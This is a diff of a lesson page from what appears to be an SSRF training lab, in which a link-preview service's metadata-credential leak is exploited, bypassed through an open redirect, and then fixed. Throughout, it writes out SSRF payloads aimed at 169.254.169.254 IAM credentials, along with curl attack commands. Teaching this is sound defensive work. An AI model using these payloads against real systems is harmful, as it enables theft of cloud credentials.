@@ -16,25 +16,39 @@ guide-2-field: secret
 guide-2-submit: default
 guide-3-field: link
 guide-3-submit: default
-guide-6-field: customer
-guide-7-field: secret
-guide-7-submit: default
+guide-4-field: customer
+guide-5-field: secret
+guide-5-submit: default
+guide-6-field: link
+guide-6-submit: default
 guide-8-field: link
 guide-8-submit: default
-guide-9-field: link
-guide-9-submit: default
-guide-13-field: customer
-guide-14-field: secret
-guide-14-submit: default
-guide-15-field: link
-guide-15-submit: default
-guide-16-field: link
-guide-16-submit: default
+guide-9-field: customer
+guide-10-field: secret
+guide-10-submit: default
+guide-11-field: link
+guide-11-submit: default
+guide-12-field: link
+guide-12-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Messages, the link preview of the first lessons.
+guide-3-why: The metadata service's credentials, as in lesson 2: the card's text is the role's access keys. The trace: fetch worker → 169.254.169.254:80 (imds).
+guide-4-why: Naive resolves the host name and refuses private, loopback and link-local addresses. Each mode has its own sign-in.
+guide-5-why: Her password.
+guide-6-why: The same link: "That address is not on the public internet." The direct link fails now: the address check works.
+guide-7-why: The attacker box asks the forum's redirector for its answer, headers only: Location: http://169.254.169.254/latest/meta-data/. A public site that sends its visitor on to the metadata service.
+guide-8-why: The forum link, with the credentials address after url=. The check sees www.fjallgear.example, public, allowed; curl follows the 302. The trace: 1 redirect → http://169.254.169.254/… The keys are back.
+guide-9-why: Fixed follows redirects itself, at most three, and checks every Location like the first link. The same sign-in.
+guide-10-why: Her password.
+guide-11-why: The forum link again: "That link redirects to an address we do not preview." The trace: hop 2 Location http://169.254.169.254/… → refused. The metadata service sees no connection.
+guide-12-why: A redirect between two allowed sites still works: the forum sends the worker on to Ledgerly, both hops checked, and the card is Ledgerly's.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-redirect
 ---
 
 ## What
+
+![The A10 network: first the link preview asks Fjallgear's forum on the stand-in internet, which answers 302; then the fetch worker follows it to the metadata service at 169.254.169.254](/img/diagrams/a10-ssrf-redirect.svg)
 
 Nordvik's link preview has been through two fixes. The team now does the check properly: the worker
 parses the link, **resolves the host name** and refuses it when the address is private, loopback or
@@ -65,114 +79,79 @@ and her password:
 midsommar-pole-7
 ```
 
-She lands on Messages. Paste the metadata service's address for the worker's own role into the Link field
-and press *Preview link*:
+She lands on Messages. As in lesson 2, the metadata service's address for the worker's own role, this time
+in a message:
 
 ```victim
 http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
-The card's text is the role's access keys, `DEMO-ACCESS-KEY-NOT-REAL` and its secret. The trace strip shows
-the worker's `curl GET` of that address. From the attacker box, signed in as Anna in the same way:
-
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-redirect/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-redirect/vulnerable/messages -d message=Hi --data-urlencode link=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'DEMO-ACCESS-KEY-NOT-REAL' | head -1
-```
+The card's text is the role's access keys, `DEMO-ACCESS-KEY-NOT-REAL` and its secret. The trace: `fetch
+worker → 169.254.169.254:80 (imds): curl GET http://169.254.169.254/… → 200 text/plain`.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The worker now resolves the host name and refuses
-private, loopback and link-local addresses. Paste the same link:
+The worker now resolves the host name and refuses private, loopback and link-local addresses. The same
+link:
 
 ```victim
 http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
-"That address is not on the public internet." The check works. Now paste a link to the forum's redirector,
-with the same address after `url=`:
+"That address is not on the public internet." The check works. Now look at what the forum's redirector
+answers. The attacker box is on the stand-in internet too, so it can ask the forum (it can never reach the
+metadata service itself):
+
+```attacker-terminal
+curl -sI 'http://www.fjallgear.example/out?url=http://169.254.169.254/latest/meta-data/' | grep -i '^location'
+```
+
+`Location: http://169.254.169.254/latest/meta-data/`: the forum sends whoever asks on to whatever follows
+`url=`. So the customer pastes a link to the forum, with the credentials address after `url=`:
 
 ```victim
 http://www.fjallgear.example/out?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
 The card shows the keys. The trace says `naive check: www.fjallgear.example → 198.51.100.80 is public →
-allowed`, then the worker's `curl GET` of the redirector link. It has **one** line for the whole fetch:
-the forum answered `302 Location: http://169.254.169.254/…`, curl followed it, and nothing looked at that
-address. From the attacker box:
+allowed`, and then the worker's fetch with its hidden hop: `fetch worker → 169.254.169.254:80 (imds): curl
+GET http://www.fjallgear.example/out?url=… → 1 redirect → http://169.254.169.254/… → 200 text/plain`. The
+forum answered `302`, curl followed it, and nothing looked at that address.
 
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-redirect/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-redirect/naive/messages -d message=Hi --data-urlencode link=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'That address is not on the public internet.'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-redirect/naive/messages -d message=Hi --data-urlencode link='http://www.fjallgear.example/out?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker' | grep -o 'DEMO-ACCESS-KEY-NOT-REAL' | head -1
-```
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-Pasted directly, the metadata address gets the allowlist's
-answer, before any request ("We show previews for links to www.fjallgear.example and
-www.ledgerly.example."). Now the redirector link that worked on Naive:
+Pasted directly, the metadata address gets the allowlist's answer before any request. The redirector link
+that worked on Naive:
 
 ```victim
 http://www.fjallgear.example/out?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
 The redirector link is allowed, so the worker fetches it, and the forum answers with the redirect. The page
-says "That link redirects to an address we do not preview." The trace shows the decision on the second
-request, `fixed: hop 2 Location http://169.254.169.254/… → refused`, and the metadata service never sees a
-connection. A redirect between two allowed sites still works, and shows the Ledgerly card:
+says "That link redirects to an address we do not preview." The trace shows the two hops side by side: the
+pinned fetch of the forum, `→ 302`, then `fixed: hop 2 Location http://169.254.169.254/… → refused`, and the
+metadata service never sees a connection. A redirect between two allowed sites still works, and shows the
+Ledgerly card:
 
 ```victim
 http://www.fjallgear.example/out?url=http://www.ledgerly.example/
-```
-
-From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-redirect/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-redirect/fixed/messages -d message=Hi --data-urlencode link=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'We show previews for links to www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-redirect/fixed/messages -d message=Hi --data-urlencode link='http://www.fjallgear.example/out?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker' | grep -o 'That link redirects to an address we do not preview.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-redirect/fixed/messages -d message=Hi --data-urlencode link='http://www.fjallgear.example/out?url=http://www.ledgerly.example/' | grep -o 'Ledgerly[^<]*' | head -1
 ```
 
 ## Why
